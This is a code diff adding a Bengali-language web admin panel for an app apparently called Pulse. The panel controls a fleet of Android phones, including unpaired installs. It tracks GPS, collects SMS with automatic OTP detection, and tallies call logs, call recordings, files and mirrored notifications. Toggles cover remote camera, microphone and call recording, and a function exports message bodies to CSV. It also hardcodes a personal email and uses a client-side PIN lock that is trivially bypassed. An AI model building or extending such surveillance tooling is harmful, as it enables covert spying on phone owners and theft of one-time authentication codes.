+                        <span class="text-[9px] text-slate-500">v${escapeHtmlText(app.ver || "1.0")} · ${formatFileBytesHuman(app.size)}</span>
+                      </div>
+                    </div>
+                  </div>
+
+                  <div class="flex flex-wrap items-center gap-1.5 pt-2 border-t border-slate-800/70">
+                    <button type="button" ${isLocked ? "disabled" : ""} onclick="sendDeviceAppsCommand('LAUNCH_APP',{pkg:'${safePkgAttr}'})" class="px-2.5 py-1.5 rounded-xl ${isLocked ? "bg-slate-800 text-slate-500 cursor-not-allowed" : "bg-emerald-600 hover:bg-emerald-500 text-white"} text-[10.5px] font-bold flex items-center gap-1 transition-all active:scale-95">
+                      <i class="ph ph-play"></i><span>ওপেন</span>
+                    </button>
+                    ${!isSelf ? `
+                      <button type="button" onclick="sendDeviceAppsCommand('${isLocked ? "UNLOCK_APP" : "LOCK_APP"}',{pkg:'${safePkgAttr}'})" class="px-2.5 py-1.5 rounded-xl ${isLocked ? "bg-emerald-500/15 hover:bg-emerald-500/25 text-emerald-300 border-emerald-500/35" : "bg-rose-500/15 hover:bg-rose-500/25 text-rose-300 border-rose-500/35"} border text-[10.5px] font-bold flex items-center gap-1 transition-all">
+                        <i class="ph ${isLocked ? "ph-lock-open" : "ph-lock"}"></i><span>${isLocked ? "আনলক" : "লক"}</span>
+                      </button>
+                    ` : ""}
+                    <button type="button" onclick="sendDeviceAppsCommand('OPEN_APP_INFO',{pkg:'${safePkgAttr}'})" class="px-2 py-1.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-slate-200 text-[10.5px] font-semibold flex items-center gap-1 transition-all" title="অ্যাপ সেটিংস">
+                      <i class="ph ph-gear"></i><span>সেটিংস</span>
+                    </button>
+                    <button type="button" onclick="sendDeviceAppsCommand('OPEN_STORE',{pkg:'${safePkgAttr}'})" class="px-2 py-1.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-cyan-300 text-[10.5px] font-semibold flex items-center gap-1 transition-all" title="Play Store">
+                      <i class="ph ph-google-play-logo"></i><span>Store</span>
+                    </button>
+                    ${!app.sys && !isSelf ? `
+                      <button type="button" onclick="confirmUninstallRemoteApp('${safePkgAttr}','${safeNameAttr}')" class="p-1.5 rounded-xl bg-slate-800 hover:bg-rose-500/20 text-slate-400 hover:text-rose-400 text-[11px] transition-all ml-auto" title="আনইনস্টল">
+                        <i class="ph ph-trash"></i>
+                      </button>
+                    ` : ""}
+                  </div>
+                </div>
+              `;
+            }).join("")}
+          </div>
+        `;
+      }
+
+      if (statsBar) {
+        statsBar.innerHTML = `
+          <span>📱 মোট অ্যাপ: <b class="text-slate-200">${st.totalApps}</b>টি &nbsp;·&nbsp; 👤 ইউজার অ্যাপ: <b class="text-indigo-300">${st.userAppsCount}</b>টি &nbsp;·&nbsp; 🔒 লক করা: <b class="text-rose-300">${st.lockedCount}</b>টি</span>
+          <span class="font-mono text-slate-500">ডিভাইস: ${escapeHtmlText(devLabel)}</span>
+        `;
+      }
+    }
+
+    // ==========================================
+    // 🛡️ UNIFIED ADMIN COMMAND CENTER ENGINE
+    // ==========================================
+    const ADMIN_AUDIT_LOGS_STORAGE_KEY = "pulse_admin_audit_logs_v1";
+    const ADMIN_BROADCAST_HISTORY_KEY = "pulse_admin_broadcasts_v1";
+    const ADMIN_PIN_HASH_STORAGE_KEY = "pulse_admin_pin_hash_v1";
+    const ADMIN_SESSION_UNLOCKED_KEY = "pulse_admin_session_unlocked_v1";
+
+    let adminActiveTab = "FLEET"; // FLEET | BROADCAST | POLICY | AUDIT
+    let adminFleetFilter = "ALL"; // ALL | ONLINE | PAIRED | UNPAIRED | OFFLINE | GPS
+    let adminFleetSearch = "";
+    let adminAuditFilter = "ALL";
+    let adminAuditLogs = [];
+    let adminBroadcastHistory = [];
+    let adminConfigUnsubscribe = null;
+    let adminRefreshTimer = null;
+    let adminConfigState = {
+      remoteCameraAllowed: true,
+      remoteMicAllowed: true,
+      autoCallRecordingPolicy: false,
+      locationTrackingPolicy: true,
+      maintenanceMode: false,
+      maintenanceBanner: "সিস্টেম নিয়মিত আপডেট ও সিঙ্কিং চলছে। অনুগ্রহ করে সংযুক্ত থাকুন।",
+      adminEmail: "rubelbank92@gmail.com",
+      adminPinEnabled: false,
+      lastBroadcastTitle: "",
+      lastBroadcastBody: "",
+      broadcastSeq: 0,
+      updatedBy: "WEB_ADMIN"
+    };
+
+    try {
+      const savedAudit = localStorage.getItem(ADMIN_AUDIT_LOGS_STORAGE_KEY);
+      if (savedAudit) {
+        const parsed = JSON.parse(savedAudit);
+        if (Array.isArray(parsed)) adminAuditLogs = parsed.slice(0, 120);
+      }
+      const savedBroadcasts = localStorage.getItem(ADMIN_BROADCAST_HISTORY_KEY);
+      if (savedBroadcasts) {
+        const parsedB = JSON.parse(savedBroadcasts);
+        if (Array.isArray(parsedB)) adminBroadcastHistory = parsedB.slice(0, 30);
+      }
+    } catch (_) {}
+
+    function hashAdminPinSimple(pin) {
+      const raw = "pulse_admin_salt_" + String(pin || "").trim();
+      let h1 = 0x811c9dc5;
+      for (let i = 0; i < raw.length; i++) {
+        h1 ^= raw.charCodeAt(i);
+        h1 = Math.imul(h1, 0x01000193);
+      }
+      return "h_" + (h1 >>> 0).toString(16);
+    }
+
+    function isAdminPanelCurrentlyLocked() {
+      const storedHash = localStorage.getItem(ADMIN_PIN_HASH_STORAGE_KEY);
+      if (!storedHash) return false;
+      return sessionStorage.getItem(ADMIN_SESSION_UNLOCKED_KEY) !== "1";
+    }
+
+    function recordAdminAuditLog(type, message) {
+      const entry = {
+        id: "log_" + Date.now() + "_" + Math.floor(Math.random() * 999),
+        type: String(type || "INFO").toUpperCase(),
+        message: String(message || ""),
+        ts: Date.now()
+      };
+      adminAuditLogs.unshift(entry);
+      if (adminAuditLogs.length > 120) adminAuditLogs = adminAuditLogs.slice(0, 120);
+      try {
+        localStorage.setItem(ADMIN_AUDIT_LOGS_STORAGE_KEY, JSON.stringify(adminAuditLogs));
+      } catch (_) {}
+      scheduleAdminPanelRefresh();
+    }
+
+    function scheduleAdminPanelRefresh() {
+      if (adminRefreshTimer) return;
+      adminRefreshTimer = setTimeout(() => {
+        adminRefreshTimer = null;
+        if (typeof renderAdminPanel === "function") {
+          renderAdminPanel();
+        }
+      }, 180);
+    }
+
+    function applyAdminMaintenanceBannerUi() {
+      const banner = document.getElementById("globalAdminMaintenanceBanner");
+      const textEl = document.getElementById("globalAdminMaintenanceText");
+      const healthBadge = document.getElementById("adminSystemHealthBadge");
+      if (banner && textEl) {
+        if (adminConfigState.maintenanceMode) {
+          banner.classList.remove("hidden");
+          textEl.innerText = adminConfigState.maintenanceBanner || "সিস্টেম মেইনটেন্যান্স নোটিশ সক্রিয় রয়েছে।";
+        } else {
+          banner.classList.add("hidden");
+        }
+      }
+      if (healthBadge) {
+        if (adminConfigState.maintenanceMode) {
+          healthBadge.className = "text-[10px] px-2.5 py-0.5 rounded-full bg-amber-500/20 text-amber-300 border border-amber-500/40 font-bold flex items-center gap-1.5";
+          healthBadge.innerHTML = `<span class="w-1.5 h-1.5 rounded-full bg-amber-400 animate-pulse"></span><span>মেইনটেন্যান্স মোড</span>`;
+        } else {
+          healthBadge.className = "text-[10px] px-2.5 py-0.5 rounded-full bg-emerald-500/20 text-emerald-300 border border-emerald-500/35 font-bold flex items-center gap-1.5";
+          healthBadge.innerHTML = `<span class="w-1.5 h-1.5 rounded-full bg-emerald-400 animate-pulse"></span><span>সিস্টেম সক্রিয়</span>`;
+        }
+      }
+    }
+
+    function attachAdminConfigListener() {
+      if (adminConfigUnsubscribe) {
+        try { adminConfigUnsubscribe(); } catch (_) {}
+        adminConfigUnsubscribe = null;
+      }
+      withPulseFirebase((fb) => {
+        try {
+          const { db, doc, onSnapshot } = fb;
+          adminConfigUnsubscribe = onSnapshot(
+            doc(db, "pairing_sessions", "pulse_pair_instant_one_shot", "admin", "config"),
+            (snap) => {
+              if (!snap.exists()) return;
+              const d = snap.data() || {};
+              adminConfigState = {
+                remoteCameraAllowed: d.remoteCameraAllowed !== false,
+                remoteMicAllowed: d.remoteMicAllowed !== false,
+                autoCallRecordingPolicy: Boolean(d.autoCallRecordingPolicy),
+                locationTrackingPolicy: d.locationTrackingPolicy !== false,
+                maintenanceMode: Boolean(d.maintenanceMode),
+                maintenanceBanner: typeof d.maintenanceBanner === "string" ? d.maintenanceBanner : adminConfigState.maintenanceBanner,
+                adminEmail: typeof d.adminEmail === "string" && d.adminEmail ? d.adminEmail : adminConfigState.adminEmail,
+                adminPinEnabled: Boolean(d.adminPinEnabled),
+                lastBroadcastTitle: typeof d.lastBroadcastTitle === "string" ? d.lastBroadcastTitle : "",
+                lastBroadcastBody: typeof d.lastBroadcastBody === "string" ? d.lastBroadcastBody : "",
+                broadcastSeq: Number(d.broadcastSeq) || 0,
+                updatedBy: typeof d.updatedBy === "string" ? d.updatedBy : "HUB"
+              };
+              applyAdminMaintenanceBannerUi();
+              scheduleAdminPanelRefresh();
+            },
+            (err) => {
+              console.warn("Admin config listener notice:", err);
+            }
+          );
+        } catch (err) {
+          console.warn("Failed attaching admin config listener:", err);
+        }
+      });
+    }
+
+    async function saveAdminConfigPatch(patch, toastTitle, toastMsg) {
+      adminConfigState = { ...adminConfigState, ...patch, updatedBy: "WEB_ADMIN" };
+      applyAdminMaintenanceBannerUi();
+      renderAdminPanel();
+
+      const fb = await waitForPulseFirebase(3000);
+      if (!fb || !fb.db || !fb.setDoc) {
+        showModalToast("অফলাইন সতর্কতা", "ফায়ারবেস সংযোগ না থাকায় লোকাল প্রিভিউ আপডেট হয়েছে।");
+        return false;
+      }
+      try {
+        const { db, doc, setDoc, serverTimestamp } = fb;
+        const payload = {
+          id: "config",
+          remoteCameraAllowed: Boolean(adminConfigState.remoteCameraAllowed),
+          remoteMicAllowed: Boolean(adminConfigState.remoteMicAllowed),
+          autoCallRecordingPolicy: Boolean(adminConfigState.autoCallRecordingPolicy),
+          locationTrackingPolicy: Boolean(adminConfigState.locationTrackingPolicy),
+          maintenanceMode: Boolean(adminConfigState.maintenanceMode),
+          maintenanceBanner: String(adminConfigState.maintenanceBanner || "").slice(0, 300),
+          adminEmail: String(adminConfigState.adminEmail || "rubelbank92@gmail.com").slice(0, 160),
+          adminPinEnabled: Boolean(adminConfigState.adminPinEnabled),
+          lastBroadcastTitle: String(adminConfigState.lastBroadcastTitle || "").slice(0, 160),
+          lastBroadcastBody: String(adminConfigState.lastBroadcastBody || "").slice(0, 1000),
+          broadcastSeq: Math.max(0, Number(adminConfigState.broadcastSeq) || 0),
+          updatedBy: "WEB_ADMIN",
+          updatedAt: serverTimestamp()
+        };
+        await setDoc(doc(db, "pairing_sessions", "pulse_pair_instant_one_shot", "admin", "config"), payload, { merge: true });
+        if (typeof addLogEntry === "function") {
+          addLogEntry("ADMIN", toastMsg || "অ্যাডমিন পলিসি আপডেট করা হয়েছে");
+        }
+        if (toastTitle) showModalToast(toastTitle, toastMsg || "সকল ডিভাইসে সিঙ্ক হয়েছে।");
+        return true;
+      } catch (err) {
+        console.warn("Failed writing admin config:", err);
+        showModalToast("সংরক্ষণ ত্রুটি", err.message || "পলিসি সংরক্ষণ করা যায়নি।");
+        return false;
+      }
+    }
+
+    function setAdminActiveTab(tab) {
+      adminActiveTab = tab || "FLEET";
+      document.querySelectorAll(".admin-tab-btn").forEach((btn) => {
+        const isSel = btn.getAttribute("data-admintab") === adminActiveTab;
+        btn.className = isSel
+          ? "admin-tab-btn px-3.5 py-2 rounded-xl text-xs font-bold bg-amber-500 text-slate-950 shadow-sm flex items-center gap-1.5 transition-all"
+          : "admin-tab-btn px-3.5 py-2 rounded-xl text-xs font-semibold text-slate-300 hover:bg-slate-800/80 flex items-center gap-1.5 transition-all";
+      });
+      renderAdminPanel();
+    }
+
+    function toggleAdminPanelLockState() {
+      const hasPin = Boolean(localStorage.getItem(ADMIN_PIN_HASH_STORAGE_KEY));
+      if (isAdminPanelCurrentlyLocked()) {
+        const inp = document.getElementById("adminUnlockPinInput");
+        if (inp) inp.focus();
+        return;
+      }
+      if (hasPin) {
+        const action = window.prompt("অপশন লিখুন: 'LOCK' (এখনই লক করুন) অথবা 'CLEAR' (PIN মুছে ফেলুন)", "LOCK");
+        if (!action) return;
+        const clean = action.trim().toUpperCase();
+        if (clean === "CLEAR") {
+          localStorage.removeItem(ADMIN_PIN_HASH_STORAGE_KEY);
+          sessionStorage.removeItem(ADMIN_SESSION_UNLOCKED_KEY);
+          saveAdminConfigPatch({ adminPinEnabled: false }, "PIN সরানো হয়েছে", "অ্যাডমিন PIN লক বন্ধ করা হয়েছে।");
+        } else {
+          sessionStorage.removeItem(ADMIN_SESSION_UNLOCKED_KEY);
+          renderAdminPanel();
+          showModalToast("🔒 প্যানেল লক", "অ্যাডমিন প্যানেল লক করা হয়েছে।");
+        }
+      } else {
+        const pin = window.prompt("নতুন অ্যাডমিন PIN লিখুন (কমপক্ষে ৪ অক্ষর):");
+        if (!pin || pin.trim().length < 4) {
+          if (pin !== null) showModalToast("অবৈধ PIN", "কমপক্ষে ৪ ডিজিট বা অক্ষরের PIN দিন।");
+          return;
+        }
+        localStorage.setItem(ADMIN_PIN_HASH_STORAGE_KEY, hashAdminPinSimple(pin.trim()));
+        sessionStorage.setItem(ADMIN_SESSION_UNLOCKED_KEY, "1");
+        saveAdminConfigPatch({ adminPinEnabled: true }, "🔒 অ্যাডমিন PIN সক্রিয়", "পরবর্তী ভিজিটে PIN দিয়ে আনলক করতে হবে।");
+      }
+    }
+
+    function submitAdminPinUnlock() {
+      const inp = document.getElementById("adminUnlockPinInput");
+      const errEl = document.getElementById("adminUnlockErrorMsg");
+      const val = (inp?.value || "").trim();
+      const storedHash = localStorage.getItem(ADMIN_PIN_HASH_STORAGE_KEY);
+      if (!storedHash || hashAdminPinSimple(val) === storedHash) {
+        sessionStorage.setItem(ADMIN_SESSION_UNLOCKED_KEY, "1");
+        if (inp) inp.value = "";
+        if (errEl) errEl.classList.add("hidden");
+        renderAdminPanel();
+        showModalToast("🔓 আনলক সফল", "অ্যাডমিন প্যানেল আনলক হয়েছে।");
+      } else {
+        if (errEl) {
+          errEl.innerText = "ভুল PIN! আবার চেষ্টা করুন।";
+          errEl.classList.remove("hidden");
+        }
+      }
+    }
+
+    async function refreshAllAdminTelemetry() {
+      renderMultiDeviceSwitcherBar();
+      if (typeof requestAllDevicesLocationRefresh === "function") {
+        await requestAllDevicesLocationRefresh();
+      }
+      if (activePairedSessionId) {
+        sendDeviceAppsCommand("REFRESH_APPS");
+      }
+      if (typeof addLogEntry === "function") {
+        addLogEntry("ADMIN", "সকল ডিভাইসের লোকেশন, অ্যাপস ও সেশন স্ট্যাটাস রিফ্রেশ রিকোয়েস্ট পাঠানো হয়েছে।");
+      }
+      renderAdminPanel();
+    }
+
+    async function pingDeviceFromAdmin(sessionId, deviceName) {
+      if (!sessionId) return;
+      const fb = await waitForPulseFirebase(3000);
+      if (!fb || !fb.db || !fb.setDoc) {
+        showModalToast("সংযোগ ত্রুটি", "ফায়ারবেস সংযোগ প্রস্তুত নয়।");
+        return;
+      }
+      const notifId = "admin_ping_" + Date.now() + "_" + Math.floor(Math.random() * 900 + 100);
+      try {
+        await fb.setDoc(fb.doc(fb.db, "pairing_sessions", sessionId, "notifications", notifId), {
+          id: notifId,
+          title: "🛡️ অ্যাডমিন পিং: " + (deviceName || "Device"),
+          body: "ওয়েব অ্যাডমিন প্যানেল থেকে সংযোগ যাচাই ও সতর্কবার্তা পাঠানো হয়েছে।",
+          appName: "Pulse Admin",
+          packageName: "com.aistudio.pulsesms.admin",
+          sourceDevice: "WEB",
+          category: "WEB_ALERT",
+          isTest: true,
+          createdAt: fb.serverTimestamp()
+        });
+        if (typeof addLogEntry === "function") {
+          addLogEntry("ADMIN", `ডিভাইসে পিং পাঠানো হয়েছে: ${deviceName || sessionId}`);
+        }
+        showModalToast("🔔 পিং পাঠানো হয়েছে", `${deviceName || sessionId}-এ নোটিফিকেশন পাঠানো হয়েছে।`);
+      } catch (err) {
+        showModalToast("ত্রুটি", err.message || "পিং পাঠানো যায়নি।");
+      }
+    }
+
+    async function forceDisconnectDeviceFromAdmin(sessionId, deviceId, deviceName) {
+      if (!sessionId) return;
+      const ok = window.confirm(`আপনি কি "${deviceName || sessionId}" ডিভাইসটি রিমোটলি ডিসকানেক্ট করতে চান?`);
+      if (!ok) return;
+
+      const fb = await waitForPulseFirebase(3000);
+      if (fb && fb.db && fb.setDoc) {
+        try {
+          await fb.setDoc(fb.doc(fb.db, "pairing_sessions", sessionId), {
+            sessionId: sessionId,
+            status: "DISCONNECTED",
+            updatedAt: fb.serverTimestamp()
+          }, { merge: true });
+
+          if (deviceId) {
+            await fb.setDoc(
+              fb.doc(fb.db, "pairing_sessions", "pulse_pair_instant_one_shot", "devices", String(deviceId)),
+              {
+                deviceId: String(deviceId),
+                deviceName: String(deviceName || "Android Phone").slice(0, 120),
+                sessionId: String(sessionId),
+                isOnline: false,
+                updatedAt: fb.serverTimestamp()
+              },
+              { merge: true }
+            );
+          }
+        } catch (err) {
+          console.warn("Remote disconnect write notice:", err);
+        }
+      }
+      disconnectPairedDevice(sessionId);
+      if (typeof addLogEntry === "function") {
+        addLogEntry("ADMIN", `ডিভাইস ডিসকানেক্ট করা হয়েছে: ${deviceName || sessionId}`);
+      }
+      renderAdminPanel();
+    }
+
+    function applyAdminBroadcastPreset(title, body) {
+      const tEl = document.getElementById("adminBroadcastTitleInput");
+      const bEl = document.getElementById("adminBroadcastBodyInput");
+      if (tEl) tEl.value = title;
+      if (bEl) bEl.value = body;
+    }
+
+    async function sendGlobalAdminBroadcast() {
+      const tEl = document.getElementById("adminBroadcastTitleInput");
+      const bEl = document.getElementById("adminBroadcastBodyInput");
+      const title = (tEl?.value || "").trim().slice(0, 160);
+      const body = (bEl?.value || "").trim().slice(0, 1000);
+      if (!title || !body) {
+        showModalToast("তথ্য অসম্পূর্ণ", "ব্রডকাস্টের শিরোনাম এবং বার্তা লিখুন।");
+        return;
+      }
+
+      const devices = getMergedMultiDevices();
+      const targetSessionIds = Array.from(new Set([
+        ...devices.map(d => d.sessionId).filter(Boolean),
+        ...(activePairedSessionId ? [activePairedSessionId] : [])
+      ]));
+
+      const fb = await waitForPulseFirebase(3000);
+      if (!fb || !fb.db || !fb.setDoc) {
+        showModalToast("সংযোগ ত্রুটি", "ফায়ারবেস সংযোগ প্রস্তুত নয়।");
+        return;
+      }
+
+      let sentCount = 0;
+      const baseId = "bcast_" + Date.now();
+      for (const sid of targetSessionIds) {
+        try {
+          const nid = `${baseId}_${sentCount + 1}`;
+          await fb.setDoc(fb.doc(fb.db, "pairing_sessions", sid, "notifications", nid), {
+            id: nid,
+            title: "📢 " + title,
+            body: body,
+            appName: "Pulse Admin",
+            packageName: "com.aistudio.pulsesms.admin",
+            sourceDevice: "WEB",
+            category: "WEB_ALERT",
+            isTest: false,
+            createdAt: fb.serverTimestamp()
+          });
+          sentCount += 1;
+        } catch (err) {
+          console.warn("Broadcast write failed for session:", sid, err);
+        }
+      }
+
+      const nextSeq = (Number(adminConfigState.broadcastSeq) || 0) + 1;
+      await saveAdminConfigPatch({
+        lastBroadcastTitle: title,
+        lastBroadcastBody: body,
+        broadcastSeq: nextSeq
+      });
+
+      adminBroadcastHistory.unshift({
+        id: baseId,
+        title: title,
+        body: body,
+        targetCount: sentCount,
+        ts: Date.now()
+      });
+      if (adminBroadcastHistory.length > 30) adminBroadcastHistory = adminBroadcastHistory.slice(0, 30);
+      try {
+        localStorage.setItem(ADMIN_BROADCAST_HISTORY_KEY, JSON.stringify(adminBroadcastHistory));
+      } catch (_) {}
+
+      if (tEl) tEl.value = "";
+      if (bEl) bEl.value = "";
+      if (typeof addLogEntry === "function") {
+        addLogEntry("ADMIN", `গ্লোবাল ব্রডকাস্ট পাঠানো হয়েছে (${sentCount} ডিভাইসে): ${title}`);
+      }
+      renderAdminPanel();
+      showModalToast("📢 ব্রডকাস্ট সম্পন্ন!", `${sentCount} টি কানেক্টেড ডিভাইসে বার্তা পাঠানো হয়েছে।`);
+    }
+
+    function saveMaintenanceBannerFromInput() {
+      const inp = document.getElementById("adminMaintenanceBannerInput");
+      const text = (inp?.value || "").trim().slice(0, 300);
+      saveAdminConfigPatch(
+        { maintenanceBanner: text || "সিস্টেম মেইনটেন্যান্স নোটিশ সক্রিয় রয়েছে।" },
+        "ব্যানার সংরক্ষিত",
+        "মেইনটেন্যান্স নোটিশ টেক্সট আপডেট হয়েছে।"
+      );
+    }
+
+    function exportAdminData(kind) {
+      let filename = "pulse_export.json";
+      let content = "";
+      let mime = "application/json;charset=utf-8";
+
+      if (kind === "DEVICES") {
+        filename = `pulse_devices_${new Date().toISOString().slice(0, 10)}.json`;
+        content = JSON.stringify(getMergedMultiDevices(), null, 2);
+      } else if (kind === "SMS_CSV") {
+        filename = `pulse_sms_${new Date().toISOString().slice(0, 10)}.csv`;
+        mime = "text/csv;charset=utf-8";
+        const msgs = (Array.isArray(pairedSessionMessages) && pairedSessionMessages.length > 0) ? pairedSessionMessages : loadedCloudMessages;
+        const rows = [["id", "threadAddress", "sender", "category", "isIncoming", "body"]];
+        msgs.forEach((m) => {
+          const esc = (v) => `"${String(v || "").replace(/"/g, '""')}"`;
+          rows.push([esc(m.id), esc(m.threadAddress), esc(m.senderAddress), esc(m.category), esc(m.isIncoming), esc(m.body)]);
+        });
+        content = rows.map(r => r.join(",")).join("\n");
+      } else {
+        filename = `pulse_audit_logs_${new Date().toISOString().slice(0, 10)}.json`;
+        content = JSON.stringify(adminAuditLogs, null, 2);
+      }
+
+      try {
+        const blob = new Blob([content], { type: mime });
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement("a");
+        a.href = url;
+        a.download = filename;
+        document.body.appendChild(a);
+        a.click();
+        document.body.removeChild(a);
+        URL.revokeObjectURL(url);
+        if (typeof addLogEntry === "function") {
+          addLogEntry("ADMIN", `ডেটা এক্সপোর্ট সম্পন্ন: ${filename}`);
+        }
+        showModalToast("📥 ডাউনলোড শুরু", `${filename} ডাউনলোড হচ্ছে।`);
+      } catch (err) {
+        showModalToast("এক্সপোর্ট ব্যর্থ", err.message || "ফাইল তৈরি করা যায়নি।");
+      }
+    }
+
+    function clearAdminAuditLogs() {
+      adminAuditLogs = [];
+      try { localStorage.removeItem(ADMIN_AUDIT_LOGS_STORAGE_KEY); } catch (_) {}
+      renderAdminPanel();
+      showModalToast("🧹 লগ পরিষ্কার", "অ্যাডমিন অডিট লগ পরিষ্কার করা হয়েছে।");
+    }
+
+    function formatRelativeSeenBn(ms) {
+      if (!ms || ms <= 0) return "অজানা";
+      const diffSec = Math.max(0, Math.floor((Date.now() - ms) / 1000));
+      if (diffSec < 60) return "এইমাত্র";
+      const mins = Math.floor(diffSec / 60);
+      if (mins < 60) return `${mins} মি আগে`;
+      const hrs = Math.floor(mins / 60);
+      if (hrs < 24) return `${hrs} ঘ আগে`;
+      return `${Math.floor(hrs / 24)} দিন আগে`;
+    }
+
+    function renderAdminPanel() {
+      const kpiGrid = document.getElementById("adminKpiGrid");
+      const tabContainer = document.getElementById("adminTabContentContainer");
+      const lockGate = document.getElementById("adminLockGateCard");
+      const workspace = document.getElementById("adminWorkspaceBody");
+      const lockBtnText = document.getElementById("adminLockToggleBtnText");
+      const emailChip = document.getElementById("adminEmailChip");
+      if (!kpiGrid || !tabContainer) return;
+
+      const userEmail = window.PulseFirebase?.auth?.currentUser?.email || adminConfigState.adminEmail || "rubelbank92@gmail.com";
+      if (emailChip) emailChip.innerText = userEmail;
+
+      const isLocked = isAdminPanelCurrentlyLocked();
+      if (lockGate && workspace) {
+        lockGate.classList.toggle("hidden", !isLocked);
+        workspace.classList.toggle("hidden", isLocked);
+      }
+      if (lockBtnText) {
+        const hasPin = Boolean(localStorage.getItem(ADMIN_PIN_HASH_STORAGE_KEY));
+        lockBtnText.innerText = isLocked ? "লক করা" : (hasPin ? "PIN লক/পরিবর্তন" : "PIN সেট করুন");
+      }
+      if (isLocked) return;
+
+      const devices = getMergedMultiDevices();
+      const uniqueByInstallMap = new Map();
+      devices.forEach((d) => {
+        const key = (d.deviceId && String(d.deviceId).trim()) || d.sessionId;
+        if (!key) return;
+        const prev = uniqueByInstallMap.get(key);
+        if (!prev || (d.isOnline && !prev.isOnline) || ((d.lastSeenMs || 0) > (prev.lastSeenMs || 0))) {
+          uniqueByInstallMap.set(key, d);
+        }
+      });
+      const uniqueInstalledDevices = Array.from(uniqueByInstallMap.values());
+      const totalInstalls = uniqueInstalledDevices.length;
+      const onlineDevices = uniqueInstalledDevices.filter(d => d.isOnline).length;
+      const pairedDevicesCount = uniqueInstalledDevices.filter(d => d.isPaired || !String(d.sessionId || "").startsWith("pulse_pair_dev_")).length;
+      const unpairedInstallsCount = Math.max(0, totalInstalls - pairedDevicesCount);
+      const gpsActiveDevices = uniqueInstalledDevices.filter(d => typeof d.latitude === "number" && typeof d.longitude === "number").length;
+
+      const activeSmsList = (Array.isArray(pairedSessionMessages) && pairedSessionMessages.length > 0) ? pairedSessionMessages : loadedCloudMessages;
+      const otpCount = activeSmsList.filter(m => String(m.category || "").toUpperCase() === "OTP" || /\b\d{4,8}\b/.test(String(m.body || ""))).length;
+      const callLogsTotal = Array.isArray(pairedSessionCallLogs) ? pairedSessionCallLogs.length : 0;
+      const recordingsTotal = Array.isArray(pairedSessionCallRecordings) ? pairedSessionCallRecordings.length : 0;
+      const appsTotal = Number(remoteDeviceAppsState?.totalApps) || 0;
+      const lockedAppsTotal = Number(remoteDeviceAppsState?.lockedCount) || 0;
+      const filesTotal = (Number(remoteFileManagerState?.totalFolders) || 0) + (Number(remoteFileManagerState?.totalFiles) || 0);
+      const notifsTotal = Array.isArray(sessionMirroredNotifications) ? sessionMirroredNotifications.length : 0;
+
+      kpiGrid.innerHTML = `
+        <div class="p-3.5 rounded-2xl bg-slate-950/80 border border-emerald-500/25 flex flex-col justify-between gap-1.5">
+          <div class="flex items-center justify-between text-[11px] text-slate-400 font-semibold">
+            <span>মোট অ্যাপ ইনস্টল</span>
+            <i class="ph ph-device-mobile text-emerald-400 text-base"></i>
+          </div>
+          <div class="text-xl font-extrabold text-white">${totalInstalls} <span class="text-xs font-medium text-slate-400">মোবাইল</span></div>
+          <div class="text-[10px] text-emerald-300 font-semibold">🟢 অনলাইন: ${onlineDevices} · 🔗 পেয়ার্ড: ${pairedDevicesCount} · 📍 ${gpsActiveDevices}</div>
+        </div>
+
+        <div class="p-3.5 rounded-2xl bg-slate-950/80 border border-cyan-500/25 flex flex-col justify-between gap-1.5">
+          <div class="flex items-center justify-between text-[11px] text-slate-400 font-semibold">
+            <span>মেসেজ ও OTP</span>
+            <i class="ph ph-chat-centered-text text-cyan-400 text-base"></i>
+          </div>
+          <div class="text-xl font-extrabold text-white">${activeSmsList.length}</div>
+          <div class="text-[10px] text-cyan-300 font-semibold">🔐 OTP শনাক্ত: ${otpCount}টি</div>
+        </div>
+
+        <div class="p-3.5 rounded-2xl bg-slate-950/80 border border-violet-500/25 flex flex-col justify-between gap-1.5">
+          <div class="flex items-center justify-between text-[11px] text-slate-400 font-semibold">
+            <span>কল ও রেকর্ডিং</span>
+            <i class="ph ph-phone-call text-violet-400 text-base"></i>
+          </div>
+          <div class="text-xl font-extrabold text-white">${callLogsTotal}</div>
+          <div class="text-[10px] text-amber-300 font-semibold">🎙️ রেকর্ডিং: ${recordingsTotal}টি</div>
+        </div>
+
+        <div class="p-3.5 rounded-2xl bg-slate-950/80 border border-indigo-500/25 flex flex-col justify-between gap-1.5">
+          <div class="flex items-center justify-between text-[11px] text-slate-400 font-semibold">
+            <span>অ্যাপস ও লক</span>
+            <i class="ph ph-app-window text-indigo-400 text-base"></i>
+          </div>
+          <div class="text-xl font-extrabold text-white">${appsTotal}</div>
+          <div class="text-[10px] ${lockedAppsTotal > 0 ? "text-rose-300" : "text-indigo-300"} font-semibold">🔒 লকড অ্যাপ: ${lockedAppsTotal}টি</div>
+        </div>
+
+        <div class="p-3.5 rounded-2xl bg-slate-950/80 border border-amber-500/25 flex flex-col justify-between gap-1.5 col-span-2 sm:col-span-1">
+          <div class="flex items-center justify-between text-[11px] text-slate-400 font-semibold">
+            <span>ফাইল ও নোটিফ</span>
+            <i class="ph ph-folder-open text-amber-400 text-base"></i>
+          </div>
+          <div class="text-xl font-extrabold text-white">${filesTotal}</div>
+          <div class="text-[10px] text-amber-300 font-semibold">🔔 নোটিফিকেশন: ${notifsTotal}টি</div>
+        </div>
+      `;
+
+      if (adminActiveTab === "FLEET") {
+        const q = adminFleetSearch.trim().toLowerCase();
+        const filteredDevices = uniqueInstalledDevices.filter((d) => {
+          const hasGps = typeof d.latitude === "number" && typeof d.longitude === "number";
+          const isDevPaired = Boolean(d.isPaired) || !String(d.sessionId || "").startsWith("pulse_pair_dev_");
+          const matchesFilter =
+            adminFleetFilter === "ALL" ||
+            (adminFleetFilter === "ONLINE" && d.isOnline) ||
+            (adminFleetFilter === "PAIRED" && isDevPaired) ||
+            (adminFleetFilter === "UNPAIRED" && !isDevPaired) ||
+            (adminFleetFilter === "OFFLINE" && !d.isOnline) ||
+            (adminFleetFilter === "GPS" && hasGps);
+          const matchesQ = !q ||
+            String(d.deviceName || "").toLowerCase().includes(q) ||
+            String(d.sessionId || "").toLowerCase().includes(q) ||
+            String(d.deviceId || "").toLowerCase().includes(q) ||
+            String(d.osVersion || "").toLowerCase().includes(q);
+          return matchesFilter && matchesQ;
+        });
+
+        tabContainer.innerHTML = `
+          <div class="space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2 px-3 py-2 rounded-xl bg-sky-500/10 border border-sky-500/25 text-[11px] text-sky-200">
+              <div class="flex items-center gap-2">
